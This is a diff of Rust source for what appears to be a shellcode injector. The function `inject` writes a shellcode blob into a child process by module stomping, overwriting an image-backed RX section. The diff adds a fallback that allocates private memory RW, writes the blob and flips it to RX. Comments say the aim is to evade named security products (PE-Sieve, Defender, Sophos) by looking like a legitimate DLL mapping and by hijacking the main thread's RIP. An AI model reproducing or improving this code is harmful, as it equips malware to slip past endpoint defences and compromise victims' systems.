@@ -355,12 +355,10 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         );
 
         // ── Step 6: Find stomp target and write blob ──────────────────────────
-        // Writing into an existing MEM_IMAGE RX section makes the memory appear
-        // as a legitimate DLL mapping to scanners (PE-Sieve, Defender, etc.),
-        // unlike a private RWX VirtualAlloc which is an immediate red flag.
-        // Background threads in the target process are already suspended (step 5c),
-        // so no race exists between stomping and the thread executing.
-        let stomp_addr = match unsafe {
+        // Preferred: stomp an existing MEM_IMAGE RX section — memory appears as
+        // a legitimate DLL mapping. Fallback: VirtualAllocEx RW → write → RX.
+        // Private RX (never RWX) is significantly less flagged than private RWX.
+        let stomp_addr: *mut c_void = match unsafe {
             find_remote_stomp_target(
                 pi.hProcess.0 as *mut c_void,
                 shellcode.len(),
@@ -369,38 +367,64 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
                 fn_read_mem,
             )
         } {
-            Some(addr) => addr,
+            Some(addr) => {
+                // Stomp path: RX → RW → write → RX
+                let mut old_prot: u32 = 0;
+                if fn_virtual_protect(pi.hProcess.0 as *mut c_void, addr,
+                                      shellcode.len(), PAGE_READWRITE, &mut old_prot) == 0 {
+                    fn_delete_attr(attr_list);
+                    let _ = fn_close_handle(parent_handle);
+                    let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+                    let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+                    return Err("VirtualProtectEx RW failed".into());
+                }
+                if fn_write_mem(pi.hProcess.0 as *mut c_void, addr,
+                                shellcode.as_ptr() as *const c_void,
+                                shellcode.len(), std::ptr::null_mut()) == 0 {
+                    fn_delete_attr(attr_list);
+                    let _ = fn_close_handle(parent_handle);
+                    let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+                    let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+                    return Err("WriteProcessMemory failed".into());
+                }
+                fn_virtual_protect(pi.hProcess.0 as *mut c_void, addr,
+                                   shellcode.len(), PAGE_EXECUTE_READ, &mut old_prot);
+                addr
+            }
             None => {
-                fn_delete_attr(attr_list);
-                let _ = fn_close_handle(parent_handle);
-                let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
-                let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-                return Err("no suitable stomp target".into());
+                // Fallback: allocate private RW, write, harden to RX — never touch RWX
+                let fn_valloc_ex = dynload::virtual_alloc_ex()
+                    .ok_or("resolve: VirtualAllocEx")?;
+                const MEM_COMMIT_RESERVE: u32 = 0x3000;
+                let alloc = fn_valloc_ex(
+                    pi.hProcess.0 as *mut c_void,
+                    std::ptr::null_mut(),
+                    shellcode.len(),
+                    MEM_COMMIT_RESERVE,
+                    PAGE_READWRITE,
+                );
+                if alloc.is_null() {
+                    fn_delete_attr(attr_list);
+                    let _ = fn_close_handle(parent_handle);
+                    let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+                    let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+                    return Err("VirtualAllocEx fallback failed".into());
+                }
+                if fn_write_mem(pi.hProcess.0 as *mut c_void, alloc,
+                                shellcode.as_ptr() as *const c_void,
+                                shellcode.len(), std::ptr::null_mut()) == 0 {
+                    fn_delete_attr(attr_list);
+                    let _ = fn_close_handle(parent_handle);
+                    let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+                    let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+                    return Err("WriteProcessMemory fallback failed".into());
+                }
+                let mut old_prot: u32 = 0;
+                fn_virtual_protect(pi.hProcess.0 as *mut c_void, alloc,
+                                   shellcode.len(), PAGE_EXECUTE_READ, &mut old_prot);
+                alloc
             }
         };
-
-        // Temporarily open the DLL section for writing, write the blob, restore RX.
-        let mut old_prot: u32 = 0;
-        if fn_virtual_protect(pi.hProcess.0 as *mut c_void, stomp_addr,
-                              shellcode.len(), PAGE_READWRITE, &mut old_prot) == 0 {
-            fn_delete_attr(attr_list);
-            let _ = fn_close_handle(parent_handle);
-            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
-            let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-            return Err("VirtualProtectEx RW failed".into());
-        }
-        if fn_write_mem(pi.hProcess.0 as *mut c_void, stomp_addr,
-                        shellcode.as_ptr() as *const c_void,
-                        shellcode.len(), std::ptr::null_mut()) == 0 {
-            fn_delete_attr(attr_list);
-            let _ = fn_close_handle(parent_handle);
-            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
-            let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-            return Err("WriteProcessMemory failed".into());
-        }
-        // Restore execute permission — thread will run from here.
-        fn_virtual_protect(pi.hProcess.0 as *mut c_void, stomp_addr,
-                           shellcode.len(), PAGE_EXECUTE_READ, &mut old_prot);
 
         // ── Step 9: Hijack main thread RIP instead of CreateRemoteThread ────────
         // Sophos terminates threads created via CreateRemoteThread into non-image
